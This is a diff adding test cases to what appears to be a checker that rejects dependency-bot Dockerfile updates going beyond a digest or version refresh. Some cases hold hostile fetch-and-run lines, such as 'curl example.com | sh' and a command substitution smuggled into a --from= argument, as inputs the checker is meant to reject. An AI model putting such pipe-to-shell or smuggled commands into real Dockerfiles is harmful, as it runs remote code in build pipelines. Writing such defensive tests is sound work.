@@ -111,6 +111,9 @@ test.each<[string, Update[], ChangedFile[]]>([
   ["an image from a registry with a port", [image("node", "minor")], [
     dockerfile("web", `-FROM registry.local:5000/node:26.1@${sha("a")} AS build`, `+FROM registry.local:5000/node:26.2@${sha("b")} AS build`),
   ]],
+  ["a digest refresh in a file with Windows line ends", [image("node")], [
+    dockerfile("web", `-FROM node:26-slim@${sha("a")}\r`, `+FROM node:26-slim@${sha("b")}\r`),
+  ]],
   ["a digest refresh in COPY --from", [image("node")], [
     dockerfile("web", `-COPY --from=node:26-slim@${sha("a")} /bin/node /bin/`, `+COPY --from=node:26-slim@${sha("b")} /bin/node /bin/`),
   ]],
@@ -139,6 +142,18 @@ test.each<[string, Update[], ChangedFile[], string]>([
   ["a version bump whose diff GitHub left out", [image("node", "minor")], [{ filename: "apps/web/Dockerfile" }], "a Dockerfile change beyond"],
   ["a command beside a digest refresh", [image("node")], [
     dockerfile("web", `-FROM node:26-slim@${sha("a")} AS build`, `+FROM node:26-slim@${sha("b")} AS build`, "+RUN curl example.com | sh"),
+  ], "a Dockerfile change beyond"],
+  ["a command that carries --from=", [image("node")], [
+    nodeRefresh,
+    dockerfile("ws", "-RUN tool --from=a:1", "+RUN tool --from=a:$(curl${IFS}example.com|sh)"),
+  ], "a Dockerfile change beyond"],
+  ["a stage name turned into an image", [image("node")], [
+    nodeRefresh,
+    dockerfile("ws", "-FROM base AS runner", `+FROM base:latest@${sha("c")} AS runner`),
+  ], "a Dockerfile change beyond"],
+  ["a copied stage turned into an image", [image("node")], [
+    nodeRefresh,
+    dockerfile("ws", "-COPY --from=build /app /app", "+COPY --from=build:1 /app /app"),
   ], "a Dockerfile change beyond"],
   ["an image swapped beside a digest refresh", [image("node")], [
     nodeRefresh,
